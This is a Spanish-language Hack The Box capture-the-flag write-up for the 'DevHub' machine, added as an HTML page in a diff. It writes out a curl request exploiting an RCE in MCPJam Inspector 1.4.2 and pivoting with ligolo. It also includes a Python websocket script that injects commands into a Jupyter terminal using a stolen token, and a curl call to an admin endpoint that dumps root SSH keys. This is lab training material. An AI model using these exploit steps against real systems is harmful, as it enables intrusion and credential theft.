@@ -1,0 +1,308 @@
+<!doctype html>
+<html lang="es">
+<head><base href="../../">
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>DevHub - n30xsec</title>
+<link rel="icon" type="image/svg+xml" href="assets/icons/n30xsec.svg?v=2">
+<meta name="robots" content="noindex">
+<meta name="description" content="DevHub, una máquina medium de Hack The Box con RCE, Pivoting, Privilege Escalation.">
+<script src="js/theme.js"></script>
+<link rel="stylesheet" href="css/journal.css">
+<script type="module" src="js/journal.js"></script>
+</head>
+<body data-page="writeup">
+  <article class="report" lang="es" data-original-language="es">
+    <a class="back" href="writeups/">Writeups</a>
+    <div class="writeup-header">
+          <div class="writeup-title-container">
+            <div>
+              <h1 class="writeup-title">DevHub</h1>
+
+              <div class="writeup-meta">
+                <div class="meta-item">
+                  <svg viewBox="0 0 24 24">
+                    <rect
+                      x="3"
+                      y="4"
+                      width="18"
+                      height="18"
+                      rx="2"
+                      ry="2"
+                    ></rect>
+                    <line x1="16" y1="2" x2="16" y2="6"></line>
+                    <line x1="8" y1="2" x2="8" y2="6"></line>
+                    <line x1="3" y1="10" x2="21" y2="10"></line>
+                  </svg>
+                  <time datetime="2026-05-31">31 de mayo de 2026</time>
+                </div>
+
+                <div class="meta-item">
+                  <svg viewBox="0 0 24 24">
+                    <circle cx="12" cy="12" r="10"></circle>
+                    <polyline points="12 6 12 12 16 14"></polyline>
+                  </svg>
+                  <span>16 min de lectura</span>
+                </div>
+
+                <div class="meta-item">
+                  <span class="difficulty medium">Medium</span>
+                </div>
+
+                <div class="meta-item">
+                  <img src="assets/icons/htb-icon.svg" alt="Hack The Box" />
+                  <span>Hack The Box</span>
+                </div>
+              </div>
+
+              <div class="writeup-tags">
+                <span class="writeup-tag">Linux</span>
+                <span class="writeup-tag">RCE</span>
+                <span class="writeup-tag">Pivoting</span>
+                <span class="writeup-tag">Privilege Escalation</span>
+              </div>
+            </div>
+
+            <img
+              src="assets/images/writeups/devhub/devhub.png"
+              alt="DevHub"
+              class="machine-logo"
+            />
+          </div>
+        </div>
+
+        <!-- Contenido del Write-up -->
+        <div class="writeup-content">
+          <figure class="writeup-image"><img src="assets/images/writeups/devhub/01.png" alt="22/tcp  open ssh OpenSSH 8.9p1 Ubuntu 3ubuntu@.15 (Ubuntu Linux; protocol 2.0)" width="962" height="892" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/devhub/02.png" alt="http://10.129.2.65 302 Found CountryRESERVEDZZ, HTTPServerUbuntu Linuxnginx/1.18." width="1915" height="83" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/devhub/03.png" alt="http://devhub.htb 200 0K CountryRESERVEDZZ, HTML5, HTTPServerUbuntu Linuxnginx/1." width="1909" height="117" loading="lazy" decoding="async"></figure>
+          <p>Nginx 1.18.0</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/devhub/04.png" alt="http://10.129.2.65:6274 200 0K CountryRESERVEDZZ, HTML5, IP10.129.2.65, Scriptmod" width="1814" height="170" loading="lazy" decoding="async"></figure>
+          <p>MCPJam</p>
+          <p>Interesante</p>
+          <p>Vamos a enumerar subdominios</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/devhub/05.png" alt="and debugging tool. Used by the dev" width="1367" height="456" loading="lazy" decoding="async"></figure>
+          <p>Ok, muy interesante</p>
+          <p>Para mí que la escalada va por el puerto 8888</p>
+          <p>Pero vamos a revisar el puerto 6274</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/devhub/06.png" alt="d e«  C O &amp; Noseguro http://devhub.htb:6274" width="1919" height="936" loading="lazy" decoding="async"></figure>
+          <p>Vamos a buscar por versiones</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/devhub/07.png" alt="MCPJam Version: v1.4.2" width="244" height="74" loading="lazy" decoding="async"></figure>
+          <p>Busquemos por posibles vulnerabilidades</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/devhub/08.png" alt="MCPJam Inspector 1.4.2 (y versiones anteriores) contiene una vulnerabilidad critica" width="1503" height="848" loading="lazy" decoding="async"></figure>
+          <p>Ok</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/devhub/09.png" alt="A remote code execution (RCE) attack can be triggered by sending a simple HTTP request to " width="1130" height="332" loading="lazy" decoding="async"></figure>
+          <p>Interesante</p>
+          <p>Veamos si tenemos RCE</p>
+          <pre data-language="bash"><code>curl http://10.129.2.65:6274/api/mcp/connect --header "Content-Type: application/json" --data '{"serverConfig":{"command":"ping","args":["-c","1","10.10.14.12"],"env":{}},"serverId":"mytest"}'</code></pre>
+          <figure class="writeup-image"><img src="assets/images/writeups/devhub/10.png" alt="» curl http://10.129.2.65:6274/api/mcp/connect --header Content-Type: application/json -" width="1919" height="650" loading="lazy" decoding="async"></figure>
+          <p>Bueno</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/devhub/11.png" alt=" curl http://10.129.2.65:6274/api/mcp/connect --header Content-Type: application/json” -" width="1919" height="697" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/devhub/12.png" alt="-rW-r----- 1 analyst analyst 6021 Mar 16 21:49 server.py" width="736" height="272" loading="lazy" decoding="async"></figure>
+          <p>Ok, esto corre como analyst</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/devhub/13.png" alt="Local Address:Port" width="300" height="232" loading="lazy" decoding="async"></figure>
+          <p>Uno de esos dos puertos debe ser</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/devhub/14.png" alt="analyst 1027 0.0 2.4 182524 96320 ? Ss  14:34  0:04 /home/analyst/jupyter-env/bin/python3 " width="1919" height="57" loading="lazy" decoding="async"></figure>
+          <p>Ok, podemos suponer que ese server corre jupyter</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/devhub/15.png" alt="root 1034 0.0 0.7 37376 28792 ? i /home/analyst/upyter—env/bln/pythonB /opt/opsmcp/server" width="1430" height="75" loading="lazy" decoding="async"></figure>
+          <p>Vamos a ver qué hay por el puerto 8888</p>
+          <p>Entonces, como jupyter es un idle para python para entrenar modelos, de lograr poder ejecutar código, lo haríamos como el usuario analyst</p>
+          <p>Vamos a usar chisel para traernos ese puerto</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/devhub/16.png" alt="2026/05/31 16:28:50 server: Fingerprint &lt;redacted&gt;" width="1056" height="589" loading="lazy" decoding="async"></figure>
+          <p>Algo no funciona, pero vamos a tratar con ligolo</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/devhub/17.png" alt=" sudo ip tuntap add user $USER mode tun ligolo" width="613" height="263" loading="lazy" decoding="async"></figure>
+          <p>Nos conectamos con el agente</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/devhub/18.png" alt="WARN0000 Using default selfcert domain 'ligolo', beware of CTI, SOC and IoC!" width="1433" height="868" loading="lazy" decoding="async"></figure>
+          <p>Recordemos que para localhost tiene una ruta específica</p>
+          <p>Así que vamos a agregarla</p>
+          <pre data-language=""><code>sudo ip route add 240.0.0.1/4 dev ligolo</code></pre>
+          <figure class="writeup-image"><img src="assets/images/writeups/devhub/19.png" alt="mcp-dev@devhub: /tmp$ ./agent -connect 10.10.14.12:11601 -ignore-cert" width="1842" height="890" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/devhub/20.png" alt="d « } O &amp; Noseguro http://240.0.0.1:8888/lab?" width="883" height="335" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/devhub/21.png" alt="- Coplr Cotracr todo Expandir todo ¥ Fiar jsON" width="671" height="364" loading="lazy" decoding="async"></figure>
+          <p>Bueno, interesante</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/devhub/22.png" alt="81" width="757" height="462" loading="lazy" decoding="async"></figure>
+          <p>Parece que nos hace falta un token para jupyter</p>
+          <p>Entonces, debemos buscar un token, vamos a correr pspy</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/devhub/23.png" alt="2026/05/31 17:12:26 CMD: UID=1002 PID=1027  /home/analyst/jupyter-env/bin/python3 /home/a" width="1917" height="169" loading="lazy" decoding="async"></figure>
+          <p>Tenemos el token</p>
+          <pre data-language=""><code>&lt;redacted&gt;</code></pre>
+          <p>Pero el token como lo pasamos?</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/devhub/24.png" alt="curl -v -H Authorization: token &lt;redacted&gt; 'http://240.0" width="1626" height="529" loading="lazy" decoding="async"></figure>
+          <p>Bueno, parece que hay un problema cuando nos conectamos desde fuera aún con ligolo</p>
+          <p>Bueno, jupyter parece que bloquea llamadas que no sean con Host 127.0.0.1</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/devhub/25.png" alt="GET /?token=a7f3b2c9d8el1f4a5b6c7d8e9f0alb2c3d4e5f6a7 HTTP/1.1" width="1851" height="747" loading="lazy" decoding="async"></figure>
+          <p>Ahí sí nos permite</p>
+          <p>Vamos a salvar a .html para verlo en el navegador</p>
+          <p>Hay unas cuantas rutas que deberíamos ver</p>
+          <p>+ /lab + /extension</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/devhub/26.png" alt=" curl -s -H Authorization: token &lt;redacted&gt; 'http://240.0" width="1912" height="573" loading="lazy" decoding="async"></figure>
+          <p>Ok, para no perder tiempo, vamos a crear una regla de match and replace en burpsuite</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/devhub/27.png" alt="(@ specify the details of the matchyreplace rule." width="827" height="532" loading="lazy" decoding="async"></figure>
+          <p>Y desde el navegador ya podríamos acceder</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/devhub/28.png" alt="R No seguro  http://240.0.0.1:8888/login?next" width="1368" height="1036" loading="lazy" decoding="async"></figure>
+          <p>Pegamos el token</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/devhub/29.png" alt="# MCPJam Inspector x Jupyter server x  http://127.0.0.1/Lhtml x  +" width="1148" height="341" loading="lazy" decoding="async"></figure>
+          <p>No existe ni lab ni api/tokens</p>
+          <p>Ok, pero es un problema de rutas</p>
+          <p>Vamos a agregar</p>
+          <pre data-language=""><code>Authorization: token &lt;redacted&gt;</code></pre>
+          <p>Como match and replace</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/devhub/30.png" alt="Guardar Copiar (Contraer todo, Expandir todo Y Fitrar JSON" width="874" height="729" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/devhub/31.png" alt="= MCPlam nspector B Running a public Jupyter x  +" width="1687" height="566" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/devhub/32.png" alt="«  No seguro  http://240.0.0.1:8888/notebooks/quarterly_analysis.ipyn" width="1701" height="684" loading="lazy" decoding="async"></figure>
+          <p>Ok, veamos si podemos ejecutar</p>
+          <p>Entonces, jupyter tiene una función de terminales por websocket a la cuál nosotros podemos tratar de conectarnos, ya que no nos deja iniciar una desde la interfaz por problemas de kernel al parecer</p>
+          <p>Entonces, primero debemos obtener el nombre de la misma</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/devhub/33.png" alt="3 User-Agent: Mozilla/5.@ (X11; Linux x86_64; Tv:145.0) Gecko/20100101 Firefox/145.0 3 C" width="1434" height="546" loading="lazy" decoding="async"></figure>
+          <p>Se llama 1</p>
+          <p>Entonces, con el siguiente script podemos realizar una conexión websocket al terminal</p>
+          <pre data-language="python"><code>import socket
+import base64
+import hashlib
+import os
+import json
+
+def create_websocket_key():
+    return base64.b64encode(os.urandom(16)).decode('utf-8')
+
+def send_websocket_frame(sock, data):
+    frame = bytearray()
+    frame.append(0x81)
+    encoded = data.encode()
+    length = len(encoded)
+    if length &lt;= 125:
+        frame.append(0x80 | length)  # con máscara
+    elif length &lt;= 65535:
+        frame.append(0x80 | 126)
+        frame.extend(length.to_bytes(2, 'big'))
+    else:
+        frame.append(0x80 | 127)
+        frame.extend(length.to_bytes(8, 'big'))
+    
+    # Máscara obligatoria en frames cliente-&gt;servidor
+    mask = os.urandom(4)
+    frame.extend(mask)
+    frame.extend(bytes([b ^ mask[i % 4] for i, b in enumerate(encoded)]))
+    sock.sendall(frame)
+
+def recv_websocket_frame(sock):
+    def recv_exact(n):
+        buf = b''
+        while len(buf) &lt; n:
+            chunk = sock.recv(n - len(buf))
+            if not chunk:
+                raise ConnectionError("Socket cerrado")
+            buf += chunk
+        return buf
+
+    header = recv_exact(2)
+    opcode = header[0] &amp; 0x0F
+    masked = (header[1] &amp; 0x80) &gt;&gt; 7
+    length = header[1] &amp; 0x7F
+
+    if length == 126:
+        length = int.from_bytes(recv_exact(2), 'big')
+    elif length == 127:
+        length = int.from_bytes(recv_exact(8), 'big')
+
+    mask = recv_exact(4) if masked else None
+    data = recv_exact(length)
+
+    if masked:
+        data = bytes([data[i] ^ mask[i % 4] for i in range(length)])
+
+    return opcode, data.decode('utf-8', errors='replace')
+
+host = "127.0.0.1"
+port = 8888
+token = "&lt;redacted&gt;"
+terminal_name = "4"
+
+sock = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
+sock.connect((host, port))
+sock.settimeout(5)
+
+ws_key = create_websocket_key()
+
+handshake = (
+    f"GET /terminals/websocket/{terminal_name}?token={token} HTTP/1.1\r\n"
+    f"Host: 127.0.0.1:8888\r\n"
+    f"Upgrade: websocket\r\n"
+    f"Connection: Upgrade\r\n"
+    f"Sec-WebSocket-Key: {ws_key}\r\n"
+    f"Sec-WebSocket-Version: 13\r\n"
+    f"Origin: http://127.0.0.1:8888\r\n"
+    f"\r\n"
+)
+
+sock.sendall(handshake.encode())
+
+# Leer respuesta HTTP completa
+response = b""
+while b"\r\n\r\n" not in response:
+    response += sock.recv(1024)
+
+response_str = response.decode()
+first_line = response_str.split('\r\n')[0]
+print("Handshake:", first_line)
+
+if "101" not in first_line:
+    print("❌ Falló. Respuesta completa:")
+    print(response_str)
+    sock.close()
+    exit()
+
+print("Conectado al terminal\n")
+
+# Enviar comando
+send_websocket_frame(sock, '["stdin", "ping -c 1 10.10.14.12\\n"]')
+
+# Leer respuestas (puede llegar en múltiples frames)
+import time
+time.sleep(0.5)
+
+for _ in range(10):
+    try:
+        opcode, data = recv_websocket_frame(sock)
+        parsed = json.loads(data)
+        if parsed[0] == "stdout":
+            print(parsed[1], end="")
+    except (socket.timeout, ConnectionError):
+        break
+
+send_websocket_frame(sock, '["stdin", "exit\\n"]')
+sock.close()</code></pre>
+          <figure class="writeup-image"><img src="assets/images/writeups/devhub/34.png" alt="64 bytes from 10.10.14.12: icmp_seq=1 ttl=63 time=109 ms" width="1919" height="672" loading="lazy" decoding="async"></figure>
+          <p>Nos enviamos una reverse shell</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/devhub/35.png" alt="3 User-Agent: Mozilla/5.@ (X11; Linux x86_64; Tv:145.0) Gecko/20100101 Firefox/145.0 3 C" width="1311" height="613" loading="lazy" decoding="async"></figure>
+          <p>Creamos la terminal y esa ponemos en el script</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/devhub/36.png" alt="% Total % Received % Xferd Average Speed Time mcp-dev@devhub: /tmp$" width="1774" height="792" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/devhub/37.png" alt="analyst@devhub:~$ whoami" width="475" height="144" loading="lazy" decoding="async"></figure>
+          <p>Metemos nuestra clave ssh pública como autorizada</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/devhub/38.png" alt="drwxr-x--- 10 analyst analyst 4096" width="898" height="596" loading="lazy" decoding="async"></figure>
+          <p>Es la key del otro servicio</p>
+          <p>Vamos a ver qué podemos hacer con la misma</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/devhub/39.png" alt="~rw-r----- 1 analyst analyst 6021 Mar 16 21:49 /opt/opsmcp/server.py" width="891" height="132" loading="lazy" decoding="async"></figure>
+          <p>Vamos a transferirnos el script para analizarlo</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/devhub/40.png" alt="root: $6$rounds=656000$saltsalt$hashedpas:" width="807" height="263" loading="lazy" decoding="async"></figure>
+          <p>Curioso</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/devhub/41.png" alt="warning: This dumps sensitive credentials”" width="705" height="262" loading="lazy" decoding="async"></figure>
+          <p>Pero nos deja leer las keys del root?</p>
+          <p>Coño vale</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/devhub/42.png" alt="return jsonify({error: Unauthorized, message: Valid X-API-Key header required}), 4" width="1094" height="227" loading="lazy" decoding="async"></figure>
+          <p>Tenemos que llamar a esa ruta por POST enviando data en JSON</p>
+          <p>Un parámetro name que contenga</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/devhub/43.png" alt="elif tool_name == ops._admin_dump:" width="724" height="459" loading="lazy" decoding="async"></figure>
+          <p>Que contenga</p>
+          <p>target=ssh_keys confirm=true</p>
+          <p>Vamos a tratar</p>
+          <p>Nos quedaría tal que</p>
+          <pre data-language=""><code>curl -X POST http://127.0.0.1:5000/tools/call -H 'X-API-Key: opsmcp_secret_key_4f5a6b7c8d9e0f1a' -H 'Content-Type: application/json' -d '{"name": "ops._admin_dump",  "arguments": {"target": "ssh_keys", "confirm": "true"}}'</code></pre>
+          <figure class="writeup-image"><img src="assets/images/writeups/devhub/44.png" alt="AvinwAIv8yDwyq0ac05uB20Fr/RaD1TF192ptgIXudv5STypOUHI\NG/ jqLtqP312I0NAXILwy TneB1E4h+hi2x" width="1919" height="405" loading="lazy" decoding="async"></figure>
+          <p>Ahora, nos toca parsearla</p>
+          <figure class="writeup-image"><img src="assets/images/writeups/devhub/45.png" alt="Ghm2D960W/ &lt;redacted&gt; twODIbXNS j zZWSLQRI" width="1014" height="1007" loading="lazy" decoding="async"></figure>
+          <figure class="writeup-image"><img src="assets/images/writeups/devhub/46.png" alt="Welcome to Ubuntu 22.04.5 LTS (GNU/Linux 5.15.0-179-generic x86_64)" width="914" height="764" loading="lazy" decoding="async"></figure>
+        </div>
+  </article>
+</body>
+</html>
